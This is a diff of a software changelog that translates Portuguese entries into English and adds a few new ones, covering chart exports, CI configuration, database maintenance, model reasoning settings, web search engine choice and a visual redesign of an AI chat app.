+- **Maps through the server path:** a candidate with a geographic descriptor feeds `choropleth`/`pointmap` by
+  reference, checked against the key index.
+- **Time series keep up to 120 points** (`line`, `area`, `combo`; the other series types stay at 30), so that automatic
+  zoom above 60 points can finally trigger and a daily series is not cut off after a month.
+- **A spreadsheet chart with an unknown type no longer becomes a bar.** The server never swaps the type the model chose: a type
+  that does not exist (or is missing) exports the table with a note, no chart, and logs `unknown_type`. v1 types come out as before.
+- **100% stacked bars and areas show the axis from 0% to 100%** (before 0 to 1), unless the model's format says otherwise.
+- **Model text in the `.xlsx` loses the characters XML 1.0 does not allow** (C0 controls, lone surrogates, U+FFFE and U+FFFF):
+  an unknown chart type with those characters made the spreadsheet impossible to reopen. The cleanup is single-pass and applies to all text
+  in the spreadsheet (titles, notes, labels, cells, series names, chart format).
+- **Spreadsheet sankey: flow list or matrix is decided by the table.** Any text in the first value column makes it a flow
+  list (source, target, value); rows without a target or without a value are left out of the chart and a note says how
+  many. With no text at all, it is a matrix, as before.
+- **CI: more time headroom for the E2E job**: the `e2e` job limit (`.github/workflows/ci.yml`) went from 25 to 45 minutes, because the suite (about 777 tests) was already taking 23-24 minutes and each 2.0 wave adds specs. The "Upload report" step now tolerates cancelled or timed-out runs (`continue-on-error`), so a timeout shows up as a timeout and not as an artifact error.
+- **E2E job finishes in CI**: Playwright runs with 4 workers (`E2E_WORKERS` overrides; 1 goes back to serial mode) instead of 1. The full suite drops from about 25 min (the job timeout) to about 8 min, with the same 675 tests and the same baseline.
 - **CI runs on PRs to `megabrain/ui-revamp` and is sharded.** The node suite and Playwright each run in 4 parallel shards
   (`node tests/run.mjs --shard i/n`, `playwright --shard=i/n`), with the Playwright browser cache, and a `CI gate` job is
   the single required check. Workers run focused tests locally; the gate is the CI run on the exact PR head
   ([docs/operations.md §5.4](docs/operations.md#54-fast-iteration-loop-the-ci-run-is-the-gate)).
 - The OAuth app connection settings are hidden until schedules and budget usage ship. The admin card, the account-menu connection row and the admin "not working" line no longer appear, and the app no longer calls `/api/oauth-connection`. The routes, the capability check and the migration stay for a later version.
-- **Databricks CLI ≥ 1.20 passa a ser obrigatória (a partir da 2.0.0)**: a partir da 1.20 o único motor de bundle é o
-  direct (sem Terraform). O `deploy.sh` e o `deploy.ps1` agora param cedo, com erro claro e sem deployar nada, numa CLI
-  mais antiga (1.20 e 1.28 passam; a versão menor é comparada como número). O gate de release roda `bundle plan -o json`,
-  não só `bundle validate`. Docs (en, pt-BR, es) e CONTRIBUTING atualizados. Ideia de jcsn13.
-- **A fila de compartilhamentos de agentes saiu de Configurações ▸ Administração ▸ Agentes**: ela só existe na Central
-  de observabilidade.
-- **O catálogo conhece o nível de raciocínio `none` (sem pensar), a partir de uma sonda ao vivo.** Só os
-  modelos que aceitaram `none` e deixaram de raciocinar o recebem: GPT-6.1 Terra, GPT-6 Luna, GPT-5.6
-  Luna/Terra/Sol e Kimi K3 (`reasoning_effort: 'none'`), e os Claude Haiku 5.5, Sonnet 5 e Opus 5
-  (`thinking: disabled`) e Sonnet 5.5 (`thinking: between_tools`). Omitir `thinking` não desliga o
-  raciocínio em nenhum Claude, e o Opus 5.5 não tem como desligar. Os níveis que o usuário escolhe (baixo,
-  médio, alto) e o corpo enviado a cada modelo não mudam; `none` não é aceito vindo do cliente
+- **Databricks CLI ≥ 1.20 becomes mandatory (from 2.0.0)**: from 1.20 the only bundle engine is the
+  direct one (no Terraform). `deploy.sh` and `deploy.ps1` now stop early, with a clear error and without deploying anything, on an
+  older CLI (1.20 and 1.28 pass; the minor version is compared as a number). The release gate runs `bundle plan -o json`,
+  not just `bundle validate`. Docs (en, pt-BR, es) and CONTRIBUTING updated. Idea from jcsn13.
+- **The agent share queue left Settings ▸ Administration ▸ Agents**: it only exists in the Observability Center.
+- **The catalog knows the `none` reasoning level (no thinking), from a live probe.** Only the
+  models that accepted `none` and stopped reasoning receive it: GPT-6.1 Terra, GPT-6 Luna, GPT-5.6
+  Luna/Terra/Sol and Kimi K3 (`reasoning_effort: 'none'`), and Claude Haiku 5.5, Sonnet 5 and Opus 5
+  (`thinking: disabled`) and Sonnet 5.5 (`thinking: between_tools`). Omitting `thinking` does not turn
+  reasoning off in any Claude, and Opus 5.5 has no way to turn it off. The levels the user chooses (low,
+  medium, high) and the body sent to each model do not change; `none` is not accepted coming from the client
   (`server/llm.ts`, `scripts/probe/reasoning-effort.mjs`, `docs/probe/`).
-- O isolamento entre usuários ganha o caso `model_route` (a outra usuária não lê o registro): `isolation.test.js`
-  passa a ter 22 casos (inclui a gravação tardia só pela dona) e o CI espera `--expect server/isolation.test.js=22`; o
-  caso do leitor por compartilhamento ao vivo está em `isolation.live.test.js`.
-- **A manutenção por hora não tem mais timer: o banco pode suspender.** As varreduras de retenção, de chats
-  temporários, de compartilhamentos e a nova de turnos agora começam na primeira requisição autenticada depois de
-  uma hora, em segundo plano e nunca no caminho da requisição; sem requisições, nenhuma consulta ao banco. Um carimbo
-  gravado (`maintenance_last_sweep_at`) e um advisory lock fazem N instâncias iniciarem uma só rodada. Um
-  compartilhamento expirado já é ilegível na leitura, então a limpeza tardia é segura. A migração 0040 dá à
-  identidade de manutenção as políticas da varredura de turnos. Docs de operações atualizados em EN, pt-BR e es.
-- **O keep-alive do banco para quando o usuário fica ocioso (D52).** A aba visível deixa de chamar
-  `GET /api/keepalive` depois de 10 minutos sem entrada (clique, tecla, rolagem, toque), para o Lakebase poder
-  suspender com uma aba esquecida aberta; a primeira entrada depois disso volta a chamar na hora.
+- Cross-user isolation gains the `model_route` case (the other user does not read the record): `isolation.test.js`
+  now has 22 cases (including the late write only by the owner) and CI expects `--expect server/isolation.test.js=22`; the
+  live-sharing reader case is in `isolation.live.test.js`.
+- **Hourly maintenance no longer has a timer: the database can suspend.** The retention sweeps, the
+  temporary-chat sweeps, the share sweeps and the new turns sweep now start on the first
+  authenticated request after an hour, in the background and never on the request path; with no
+  requests, no database query. A stored timestamp (`maintenance_last_sweep_at`) and an advisory lock
+  make N instances start a single round. An expired share is already unreadable on read, so the late
+  cleanup is safe. Migration 0040 gives the maintenance identity the policies for the turns sweep.
+  Operations docs updated in EN, pt-BR and es.
+- **The database keep-alive stops when the user is idle (D52).** The visible tab stops calling
+  `GET /api/keepalive` after 10 minutes without input (click, key, scroll, touch), so Lakebase can
+  suspend with a forgotten tab left open; the first input after that calls it again right away.
 
-- **O ping do keep-alive não inicia mais a manutenção (D52).** `GET /api/keepalive` deixou de acionar a manutenção
-  preguiçosa (`touchMaintenance()` em `server/middleware/auth.ts`): o app nunca acorda o banco só para limpeza.
-  Qualquer outra requisição autenticada continua acionando.
-- **Listener de rollback com folga sob o limite de 10 MB do Apps.** O `legacy.cjs` (caminho `APPKIT_BOOT=0`) tinha
-  1,4 KB de folga sob o gate de 9,5 MB; agora `pdf-parse` e `xlsx` vão para `legacy-vendor-*.cjs` ao lado dele
-  (legacy.cjs 9,53 MB → 4,14 MB). Mesmo código, mesmo gate, sem nova dependência; o teste de boot exige pelo menos 2 MB
-  de folga.
-- **Um único construtor do documento do slide (`shared/slideDocument.ts`).** A prévia, o editor e o quadro de
-  exportação do deck HTML agora montam o documento do slide pelo mesmo módulo, que concentra as regras do palco
-  1280×720, os tokens e o fallback de ativos. A saída da versão 1 é idêntica, byte a byte, à de antes, então nenhum
-  deck existente muda de aparência. O modo `check` acrescenta um CSP que bloqueia qualquer acesso à rede, base para
-  as próximas etapas de fidelidade ao design system.
-- **Cada slide vê o exemplo do design system do seu tipo.** Um slide de capa recebe a capa do design system, um de
-  encerramento o encerramento, e assim por diante (no máximo 3 exemplos por slide, até 12 mil caracteres cada). O tipo
-  vem do título do cartão, em português, inglês ou espanhol, ou de um rótulo gravado na importação: um design system
-  cujos cartões não têm tipo ganha os tipos numa única chamada barata ao importar. O primeiro slide de conteúdo é
-  gerado antes (é a âncora de estilo dos outros), e a capa vem logo depois.
-- **Um modelo que só varia a superfície mantém a sua.** Quando a capa de um design system é um `body` escuro e os demais
-  slides são claros, o slide gerado a partir dessa capa leva o fundo, a cor e o espaçamento do próprio exemplo.
-- As chamadas de slide agora usam streaming e prompt caching do gateway; o tipo de uso no ledger (`artifact` ou `chat`) é preservado (`streamChat` passa a respeitar `usageKind`).
-- **Os testes de banco exigem `PGPORT` explícito em vez de assumir a porta 55432.** Cerca de 70 arquivos de
-  teste tinham `env.PGPORT ||= '55432'`, a porta do Postgres de desenvolvimento local (`npm run local:up`), então
-  rodar a suíte sem o ambiente certo conectava nesse banco por engano. Agora todos chamam
-  `requirePgPort(env)` (`tests/helpers/requirePgPort.mjs`), que lança "PGPORT is not set…" quando a variável
-  falta, e `node tests/run.mjs` falha antes de iniciar qualquer arquivo. Um teste varre o código de teste e
-  falha se algum voltar a assumir a porta. Quem usa o banco local deve exportar `PGPORT=55432` (CONTRIBUTING
-  em en, pt-BR e es atualizado); a CI já publica o serviço nessa porta e agora a declara no passo de testes.
-  Só testes: o app e `scripts/local-postgres.sh` não mudam.
-- **Barra lateral: um botão "Fixar barra lateral" nos dois estados.** No modo que se esconde e aparece ao passar o mouse
-  agora há um controle claro para voltar a fixá-la expandida; o mesmo botão (com dica e `aria-pressed`) aparece na barra
-  fixada e na barra que aparece ao passar o mouse, funciona pelo teclado e a escolha continua salva.
-- **Configurações: a seção Admin não repete mais o selo "Admin".** Fica só o título da seção, com o ícone de escudo.
-- **Cabeçalho do chat sem o selo de custo mensal.** O gasto do mês continua na barra lateral; `/cost` abre um painel com o gasto
-  do mês, o gasto da conversa por tipo (respostas, imagens...) e os avisos de preço estimado ou sem preço configurado.
-- **As fontes sob a resposta viram um carrossel.** Em vez de uma grade com linhas de 3 cards, a faixa de
-  fontes é uma linha horizontal com 3 cards e cerca de 1/3 do próximo, o sinal de que há mais. Com mais
-  fontes do que cabem aparecem os botões de anterior/próximo; com 3 ou menos, não há prévia nem botões. Em
-  telas estreitas cabem menos cards inteiros (2, e 1 no celular), sempre com um pedaço do próximo. As setas
-  do teclado movem o foco entre os cards, e a lista tem semântica de lista para leitores de tela. O
-  "+N consultadas" continua atrás do botão, com o mesmo carrossel.
-- **A busca na web nativa é o motor padrão e o MCP gerenciado da Databricks deixa de aparecer nas listas de MCP.** O `system.ai.web_search`
-  é o backend da própria ferramenta nativa; já não é oferecido no seletor de ferramentas nem nas configurações como um MCP à parte.
-  MCPs de busca cadastrados pelo time (Tavily, Firecrawl etc.) continuam aparecendo como MCPs normais.
-- **Admins escolhem o motor de busca padrão na aba Ferramentas das configurações:** Nativo (padrão) ou um dos MCPs cadastrados no
-  catálogo. A escolha é do app inteiro (`app_settings.web_search_engine`, auditada como `web_search.engine`); o botão Web Search do
-  compositor, a decisão de cada turno e o Verificar passam a usar o motor escolhido. O kill-switch (`WEB_SEARCH_DISABLED=1`) e
-  `WEB_SEARCH_BACKEND=off` continuam valendo, e o custo da busca segue atribuído à mesma ferramenta.
-- **Correções da revisão:** o MCP gerenciado de busca também não reaparece ao digitar o nome na busca de conexões nem nas sugestões do
-  catálogo admin; quando o motor selecionado está comprovadamente fora do ar, o seletor de ferramentas mostra o aviso "Busca na web
-  indisponível" em vez de esconder o botão em silêncio; e o cache do motor deixa de ser sobrescrito por uma leitura iniciada antes de
-  uma atualização do admin.
-- `GET /api/shares/preview` devolve `authorCount`; `GET /api/shares` marca com `sourceOwnerOnly` o
-  compartilhamento feito por outra pessoa sobre uma conversa sua. `GET /api/artifacts` aceita os escopos
-  `shared_with_me` e `shared_by_me`.
-- Os códigos de erro dos compartilhamentos (`ephemeral_chat`, `copy_disabled`, `too_many_recipients`,
-  `image_unavailable`, `scim_unavailable` com `Retry-After` e os demais) têm texto em pt-BR, en e es.
-- `GET /api/shares/preview` passa a trazer `policy: { live, maxRole }`, e cada item de `GET /api/shares` traz
-  `sessionId` e `artifact` (o que o compartilhamento aponta). Não há migração.
-- **Ícones de Agentes e Custos do mockup.** A navegação lateral e as configurações usam o robô (Agentes) e as
-  moedas (Custos) do mockup; lupa, pasta, lua/sol, escudo, plug, usuários, cópia, link e sino também seguem os
-  traços do mockup, com a mesma espessura dos demais ícones.
-- **Barras de custo alinhadas.** Na aba Custos, o valor e a porcentagem vêm antes da barra, numa coluna fixa
-  alinhada à direita: todas as barras começam e terminam no mesmo ponto.
-- **Foco do chat no contêiner arredondado.** O anel retangular dentro do campo some; o foco por teclado aparece
-  como contorno (cor do token de foco) em volta de todo o contêiner arredondado.
-- **Seta dos selects afastada da borda.** Todo `<select>` nativo desenha a mesma seta, recuada da borda, e o
-  texto nunca passa por baixo dela (`client/src/index.css`).
-- **"Disponível" centralizado com o botão Verificar** na lista de resolução da busca na web (Ferramentas do admin).
-- **Nova identidade visual: acento índigo, botões primários em tinta e IBM Plex.** A camada de tokens
-  (`client/src/styles/tokens.css`) troca a paleta vermelha por índigo nos dois temas, com os papéis novos `--raised`,
-  `--action`/`--on-action`, `--code-bg`, `--chart-neg` e o gradiente `--spectrum`, a escala de texto de sete passos (mínimo
-  12 px, com `reading` 15,5/26) e os raios e tempos de movimento do novo desenho. Os nomes dos papéis não mudam, então
-  nenhum componente muda. Quatro cores do desenho foram escurecidas para atingir contraste AA (`--faint` nos dois temas,
-  `--warning` e `--success` no claro). A fonte passa a ser IBM Plex Sans, Serif e Mono, empacotada com o aplicativo
-  (pacotes `@fontsource`): não há mais chamada ao Google Fonts. A marca do prisma e o favicon foram redesenhados. O tema
-  padrão agora segue o sistema (`system`); quem já escolheu claro ou escuro mantém a escolha. Um teste novo
-  (`dsIsolation.test.ts`) garante que slides, documentos, planilhas e prévias do design system não leem tokens do
-  aplicativo.
-- **Nova casca do aplicativo: barra lateral, barra superior, histórico e avisos.** A barra lateral passa a 256 px, com a
-  marca, "Nova conversa", a busca, os atalhos e as conversas em grupos de tempo; cada projeto ganha um ponto de cor
-  derivado do seu id (oito tokens `--project-0` a `--project-7`, `lib/projectColor.ts`). No rodapé, todo usuário vê o
-  próprio gasto do mês (a mesma fonte do taxímetro, `/api/usage/summary`), o nome, o botão de tema claro/escuro e as
-  configurações. Recolhida, ou com a janela até 1100 px, a barra vira um trilho de 64 px; passar o mouse ou focar o
-  trilho abre a barra completa por cima do conteúdo (Esc fecha), e até 760 px ela é uma gaveta. A barra superior (54 px)
-  deixa de mostrar os seletores de modelo e de ferramentas (eles vão para o compositor), aceita trilha de navegação,
-  alternância do painel de artefatos e ações, e o taxímetro vira um selo com o gasto da conversa que abre o mesmo
-  detalhamento de antes. Os avisos viram uma pílula de tinta no rodapé, com ação opcional. Os botões primários do
-  histórico passam a usar a tinta (`--action`).
-  O painel que a barra lateral abre ao passar o mouse no trilho fica invisível (não mais `inert`) enquanto recolhido, e a
-  sobreposição de voz mostra a marca e o nome do modelo da conversa ativa.
-  O cartão de gasto do mês na barra lateral agora mostra o erro (com "Tentar de novo") e, se já havia um valor, o mantém
-  marcado como desatualizado; só a resposta mais recente é aplicada, então uma resposta lenta e antiga não sobrescreve o
-  total novo. O ícone de ferramentas do compositor deixa de ser uma imagem vermelha e passa a usar a cor do texto do
-  tema, e o selo de custo no celular anuncia o gasto da conversa ativa, como no desktop.
-- **Thread e mensagens no novo visual.** Cada resposta ganha um cabeçalho com a marca e a linha "com Genie Agents,
-  Python e Vector Search", montada a partir das ferramentas que o turno usou. O raciocínio e as chamadas de
-  ferramenta viram um cartão recolhível com a linha do tempo das etapas: tempo por etapa, o SQL gerado pelo Genie
-  ("Ver SQL gerado") e o código Python ("Ver código") atrás de um link, e a varredura em espectro enquanto o
-  turno trabalha (parada com movimento reduzido). O texto da resposta usa o tamanho de leitura, o balão do
-  usuário segue o novo formato e o botão "Salvar e regenerar" passa a ser o botão primário em tinta. No rodapé,
-  as ações ficam na ordem copiar, regenerar, ouvir, exportar PDF e versões ("2 de 2"), e a linha de metadados
-  mostra a marca do provedor com o nome do modelo, os tokens e o custo. Sem botões de ramificar nem de
-  avaliar.
-- **O compositor e os seletores foram redesenhados.** A mensagem agora fica num cartão elevado com o botão Enviar em tinta (neutro), e os seletores saíram do cabeçalho para dentro dele: o botão de ferramentas mostra os ícones do que está ligado e a contagem, as fontes escolhidas (Genie Agents, Vector Search, funções do Unity Catalog) viram chips removíveis acima da caixa, e há um seletor de estilo de resposta que grava o `system_prompt` do chat. O seletor de modelo mostra a marca de cada provedor, a etiqueta "Padrão", a descrição e barras de custo relativo, e o raciocínio ganhou a opção Automático (não envia nenhum esforço). O modo de voz virou um diálogo com foco, Esc e a marca do modelo.
-- **A tela inicial (nova conversa) segue a nova identidade.** Saudação em tamanho de destaque com a pergunta
-  "O que vamos analisar?", linha de apoio, três cartões de início (Analisar dados, Criar um artefato, Pesquisar
-  documentos) que preenchem o campo de mensagem, e um seletor opcional para começar dentro de um projeto, com
-  teclado e foco tratados (setas, Esc, retorno do foco). Os 4–6 atalhos anteriores deram lugar aos três cartões.
-  "Continue de onde parou" mostra as conversas recentes do próprio usuário (sem miniaturas nem dados fictícios).
-- **Painel dos estúdios e editor de apresentações no novo desenho.** O cabeçalho do painel agora mostra o ícone do tipo,
-  o nome com a linha "Apresentação · N slides", desfazer e refazer (no deck, durante a edição), o botão de exportar
-  em tinta (`--action`/`--on-action`) e fechar. A largura do painel passa a vir de `--panel-w` (`min(46vw, 760px)`,
-  mínimo de 420 px); até 1100 px ele flutua sobre o chat como diálogo, com laço de foco, e abaixo de 768 px ocupa a
-  tela inteira. No editor do deck, a barra de ferramentas vira uma trilha vertical ao lado da tela, a coluna da esquerda
-  ganha as abas Slides e Camadas (navegáveis por teclado, com a árvore de elementos acessível por teclado) e a coluna da
-  direita vira o painel Design. Ao selecionar um elemento, uma barra rápida oferece "Ajustar com IA", "Mais executivo",
-  "Encurtar" e "Traduzir" sobre a IA de escopo de elemento que já existia, com a prévia Aceitar/Descartar de sempre. Os
-  slides continuam renderizando pelo design system carregado, sem tokens do aplicativo. Sem seletor de versões,
-  comentários nem presença, e sem botão de compartilhar no painel.
-- **Configurações com a nova identidade.** O modal ganha o painel arredondado e a navegação lateral com o
-  grupo "Sua conta" (Preferências, Conexões MCP, Skills, Design system) e o grupo de administração com o selo
-  "Admin". O tema tem três opções (Sistema, Claro, Escuro), o modelo de imagem sai de "Avançado" e mostra a
-  marca do provedor, as conexões MCP usam a marca MCP e os botões primários passam a ser de tinta
+- **The keep-alive ping no longer starts maintenance (D52).** `GET /api/keepalive` no longer triggers
+  the lazy maintenance (`touchMaintenance()` in `server/middleware/auth.ts`): the app never wakes
+  the database just for cleanup. Any other authenticated request still triggers it.
+- **Rollback listener with headroom under the Apps 10 MB limit.** `legacy.cjs` (the `APPKIT_BOOT=0` path) had
+  1.4 KB of headroom under the 9.5 MB gate; now `pdf-parse` and `xlsx` go to `legacy-vendor-*.cjs` next to it
+  (legacy.cjs 9.53 MB → 4.14 MB). Same code, same gate, no new dependency; the boot test requires at least 2 MB
+  of headroom.
+- **A single slide document builder (`shared/slideDocument.ts`).** The preview, the editor and the HTML deck export
+  frame now build the slide document from the same module, which centralizes the 1280×720 stage rules, the tokens and
+  the asset fallback. The version 1 output is byte-for-byte identical to before, so no existing deck changes
+  appearance. The `check` mode adds a CSP that blocks any network access, a basis for the next design system fidelity
+  steps.
+- **Each slide sees the design system example of its own type.** A cover slide gets the design system's cover, a closing
+  slide gets its closing, and so on (at most 3 examples per slide, up to 12 thousand characters each). The type comes
+  from the card title, in Portuguese, English or Spanish, or from a label recorded at import: a design system whose
+  cards have no type gets the types in a single cheap call at import. The first content slide is generated first (it is
+  the style anchor for the others), and the cover comes right after.
+- **A template that only varies the surface keeps its own.** When a design system's cover is a dark `body` and the other
+  slides are light, the slide generated from that cover carries the example's own background, color and spacing.
+- Slide calls now use gateway streaming and prompt caching; the usage kind in the ledger (`artifact` or `chat`) is preserved (`streamChat` now honors `usageKind`).
+- The review's model calls enter the usage ledger with the type `deck_review` and count toward the budgets. The `deck_review` telemetry carries only counts and timings, never slide text.
+- **Cost breakdown names the deck visual review.** `/cost` lists the `deck_review` calls under "Deck visual review" instead of in "Other".
+- **Visual deck review is now on by default** (`DECK_VISUAL_REVIEW=full` in `app.yaml`; the server code
+  still treats an unset variable as `off`). Set it to `off` (or `check`) in `app.yaml` and redeploy to
+  turn it off. Measured on 60 decks: about US$ 0.29 per deck against US$ 0.15 without review, with
+  `deck_review` about half; tokens per deck +66% to +96%. Known limits: contrast reaches zero in only 13%
+  (reference) and 50% (control) of decks against the 95% target, the first visible element stays at about
+  14 s (model latency), and a light logo on a light background is not detected. See
+  `docs/operations.md` §6.21.
+- **Database tests require an explicit `PGPORT` instead of assuming port 55432.** About 70 test
+  files had `env.PGPORT ||= '55432'`, the port of the local development Postgres (`npm run local:up`), so
+  running the suite without the right environment connected to that database by mistake. Now all of them call
+  `requirePgPort(env)` (`tests/helpers/requirePgPort.mjs`), which throws "PGPORT is not set…" when the variable
+  is missing, and `node tests/run.mjs` fails before starting any file. A test scans the test code and
+  fails if any file goes back to assuming the port. Anyone using the local database must export `PGPORT=55432` (CONTRIBUTING
+  in en, pt-BR and es updated); CI already publishes the service on that port and now declares it in the test step.
+  Tests only: the app and `scripts/local-postgres.sh` do not change.
+- **Sidebar: a "Fixar barra lateral" button in both states.** In the mode that hides and shows on hover there is
+  now a clear control to pin it expanded again; the same button (with a hint and `aria-pressed`) appears on the
+  pinned bar and on the hover-revealed bar, works by keyboard and the choice is still saved.
+- **Settings: the Admin section no longer repeats the "Admin" badge.** Only the section title remains, with the shield icon.
+- **Chat header without the monthly cost badge.** The month's spend stays in the sidebar; `/cost` opens a panel with the
+  month's spend, the conversation's spend by type (responses, images...) and the notices for estimated price or no price configured.
+- **The sources under the response become a carousel.** Instead of a grid with rows of 3 cards, the sources strip
+  is a horizontal row with 3 cards and about 1/3 of the next one, the sign that there is more. With more sources
+  than fit, previous/next buttons appear; with 3 or fewer, there is no peek and no buttons. On narrow screens fewer
+  whole cards fit (2, and 1 on mobile), always with a piece of the next. The keyboard arrows move focus between the
+  cards, and the list has list semantics for screen readers. The "+N consultadas" stays behind the button, with the same
+  carousel.
+- **Native web search is the default engine and Databricks' managed MCP no longer appears in the MCP lists.** `system.ai.web_search`
+  is the backend of the native tool itself; it is no longer offered in the tools picker or in the settings as a separate MCP.
+  Search MCPs registered by the team (Tavily, Firecrawl, etc.) keep appearing as normal MCPs.
+- **Admins choose the default search engine in the settings Tools tab:** Native (default) or one of the MCPs registered in the
+  catalog. The choice applies to the whole app (`app_settings.web_search_engine`, audited as `web_search.engine`); the composer's
+  Web Search button, each turn's decision and Verify now use the chosen engine. The kill-switch (`WEB_SEARCH_DISABLED=1`) and
+  `WEB_SEARCH_BACKEND=off` still apply, and the search cost stays attributed to the same tool.
+- **Review fixes:** the managed search MCP also does not reappear when typing its name in the connections search or in the admin
+  catalog suggestions; when the selected engine is provably down, the tools picker shows the notice "Busca na web
+  indisponível" instead of silently hiding the button; and the engine cache is no longer overwritten by a read started before an
+  admin update.
+- `GET /api/shares/preview` returns `authorCount`; `GET /api/shares` marks with `sourceOwnerOnly` a share made
+  by someone else over a conversation of yours. `GET /api/artifacts` accepts the scopes `shared_with_me` and
+  `shared_by_me`.
+- The error codes of the shares (`ephemeral_chat`, `copy_disabled`, `too_many_recipients`, `image_unavailable`,
+  `scim_unavailable` with `Retry-After`, and the rest) have text in pt-BR, en, and es.
+- `GET /api/shares/preview` now returns `policy: { live, maxRole }`, and each item of `GET /api/shares` returns
+  `sessionId` and `artifact` (what the share points to). There is no migration.
+- **Agents and Costs icons from the mockup.** The side navigation and the settings use the mockup's
+  robot (Agents) and coins (Costs); magnifier, folder, moon/sun, shield, plug, users, copy, link and
+  bell also follow the mockup's strokes, with the same thickness as the other icons.
+- **Aligned cost bars.** In the Costs tab, the value and the percentage come before the bar, in a
+  fixed right-aligned column: all bars start and end at the same point.
+- **Chat focus on the rounded container.** The rectangular ring inside the field goes away; keyboard
+  focus appears as an outline (focus token color) around the whole rounded container.
+- **Select arrow moved away from the edge.** Every native `<select>` draws the same arrow, inset
+  from the edge, and the text never passes under it (`client/src/index.css`).
+- **"Disponível" centered with the Verify button** in the web search resolution list (admin Tools).
+- **New visual identity: indigo accent, ink primary buttons and IBM Plex.** The token layer
+  (`client/src/styles/tokens.css`) swaps the red palette for indigo in both themes, with the new roles `--raised`,
+  `--action`/`--on-action`, `--code-bg`, `--chart-neg` and the `--spectrum` gradient, the seven-step text scale (minimum
+  12 px, with `reading` 15.5/26) and the radii and motion timings of the new design. The role names do not change, so
+  no component changes. Four colors of the design were darkened to reach AA contrast (`--faint` in both themes,
+  `--warning` and `--success` in light). The font becomes IBM Plex Sans, Serif and Mono, bundled with the app
+  (`@fontsource` packages): there is no longer any call to Google Fonts. The prism mark and the favicon were redesigned. The default
+  theme now follows the system (`system`); people who already chose light or dark keep their choice. A new test
+  (`dsIsolation.test.ts`) guarantees that slides, documents, spreadsheets and design system previews do not read app
+  tokens.
+- **New app shell: sidebar, top bar, history and notices.** The sidebar becomes 256 px wide, with the
+  brand, "Nova conversa", search, shortcuts and conversations in time groups; each project gets a color dot
+  derived from its id (eight tokens `--project-0` to `--project-7`, `lib/projectColor.ts`). In the footer, every user sees their
+  own spend for the month (the same source as the cost meter, `/api/usage/summary`), their name, the light/dark theme button
+  and settings. When collapsed, or with the window up to 1100 px, the bar becomes a 64 px rail; hovering or focusing the
+  rail opens the full bar over the content (Esc closes), and up to 760 px it is a drawer. The top bar (54 px)
+  no longer shows the model and tools selectors (they move to the composer), accepts a breadcrumb trail, an
+  artifacts panel toggle and actions, and the cost meter becomes a badge with the conversation's spend that opens the same
+  breakdown as before. Notices become an ink pill in the footer, with an optional action. The primary buttons in the
+  history now use the ink (`--action`).
+  The panel the sidebar opens when hovering the rail is invisible (no longer `inert`) while collapsed, and the
+  voice overlay shows the brand and the model name of the active conversation.
+  The monthly spend card in the sidebar now shows the error (with "Tentar de novo") and, if a value was already there, keeps it
+  marked as stale; only the most recent response is applied, so a slow, old response does not overwrite the
+  new total. The composer's tools icon is no longer a red image and uses the theme's text color, and the cost badge on mobile announces the active conversation's spend, as on desktop.
+- **Thread and messages in the new look.** Each response gets a header with the brand and the line "com Genie Agents,
+  Python e Vector Search", built from the tools the turn used. Reasoning and tool
+  calls become a collapsible card with the step timeline: time per step, the SQL generated by Genie
+  ("Ver SQL gerado") and the Python code ("Ver código") behind a link, and the spectrum sweep while the
+  turn works (stopped under reduced motion). The response text uses the reading size, the user
+  bubble follows the new format and the "Salvar e regenerar" button becomes the primary ink button. In the footer,
+  actions are in the order copy, regenerate, listen, export PDF and versions ("2 de 2"), and the metadata line
+  shows the provider's brand with the model name, tokens and cost. No branch or rate
+  buttons.
+- **The composer and the pickers were redesigned.** The message now sits in an elevated card with the Send button in ink (neutral), and the pickers moved from the header into it: the tools button shows the icons of what is on and the count, the chosen sources (Genie Agents, Vector Search, Unity Catalog functions) become removable chips above the box, and there is a response style picker that writes the chat's `system_prompt`. The model picker shows each provider's mark, the "Padrão" label, the description and relative cost bars, and reasoning gained the Auto option (sends no effort). Voice mode became a dialog with focus, Esc and the model's mark.
+- **The home screen (new conversation) follows the new identity.** A greeting in display size with the question
+  "O que vamos analisar?", a support line, three start cards (Analyze data, Create an artifact, Search documents) that fill in
+  the message field, and an optional selector to start inside a project, with keyboard and focus handled (arrows, Esc,
+  focus return). The previous 4–6 shortcuts gave way to the three cards. "Continue de onde parou" shows the user's own
+  recent conversations (no thumbnails or fake data).
+- **Studios panel and presentation editor in the new design.** The panel header now shows the type icon,
+  the name with the line "Apresentação · N slides", undo and redo (in the deck, while editing), the ink export button
+  (`--action`/`--on-action`) and close. The panel width now comes from `--panel-w` (`min(46vw, 760px)`,
+  minimum 420 px); up to 1100 px it floats over the chat as a dialog, with a focus trap, and below 768 px it takes the
+  full screen. In the deck editor, the toolbar becomes a vertical rail beside the canvas, the left column
+  gains the Slides and Layers tabs (keyboard navigable, with the element tree keyboard accessible) and the right column
+  becomes the Design panel. When an element is selected, a quick bar offers "Ajustar com IA", "Mais executivo",
+  "Encurtar" and "Traduzir" on top of the element-scoped AI that already existed, with the usual Accept/Discard preview. Slides
+  still render through the loaded design system, with no app tokens. No version selector,
+  comments or presence, and no share button in the panel.
+- **Settings with the new identity.** The modal gets the rounded panel and the side navigation with the
+  "Sua conta" group (Preferences, MCP connections, Skills, Design system) and the admin group with the
+  "Admin" badge. The theme has three options (System, Light, Dark), the image model leaves "Avançado" and shows the
+  provider's brand, MCP connections use the MCP brand and primary buttons become ink
   (`bg-action`).
-- **Página de Custos redesenhada (admin).** Os totais viram quatro cartões (total no período, pessoas, por pessoa e
-  DBUs), calculados só com os dados que a página já tinha: pessoas e média por pessoa vêm da visão "Por pessoa" do mesmo
-  período, que agora é pedida uma vez por período, qualquer que seja a aba. O gráfico de barras dá lugar a linhas de
-  participação (top 10 por custo, com a fatia de cada uma), no padrão do novo visual; na aba "Por modelo", cada linha, na
-  lista e na tabela, mostra a marca do provedor, deduzida do nome do endpoint. Período e abas viram controles segmentados
-  e os botões primários (como "Tentar de novo") passam a usar a cor de ação em tinta, nos temas claro e escuro.
-  A página continua só para administradores.
-- **Projetos e Agentes com a nova identidade visual.** A página do projeto ganha trilha de navegação
-  (Projetos / nome), ponto de cor derivado do projeto, avatares dos membros, o botão "Compartilhar projeto"
-  (leva ao formulário de membros) e uma barra "Nova conversa neste projeto"; as conversas ficam na coluna
-  principal e Instruções, Arquivos e Membros na coluna lateral. A lista de agentes agora é uma grade de
-  cartões com busca, filtros por status com contagens reais e um painel de detalhes (prompt, modelo com a
-  marca do provedor, ferramentas, agenda, permissões e todas as ações) que prende o foco, fecha com Esc e
-  devolve o foco ao cartão. O seletor de modelo do editor de agentes mostra a marca do provedor. Os botões
